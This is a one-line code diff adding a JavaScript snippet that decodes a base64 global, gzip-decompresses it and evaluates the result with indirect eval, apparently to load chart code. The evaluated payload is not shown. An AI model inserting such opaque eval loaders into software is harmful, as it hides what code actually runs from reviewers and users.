@@ -1,0 +1,1 @@
+(async()=>{try{const b=Uint8Array.from(atob(window.__tauStarB64),c=>c.charCodeAt(0));const s=new Blob([b]).stream().pipeThrough(new DecompressionStream('gzip'));(0,eval)(await new Response(s).text());delete window.__tauStarB64}catch(e){console.error('Origin chart failed',e)}})();
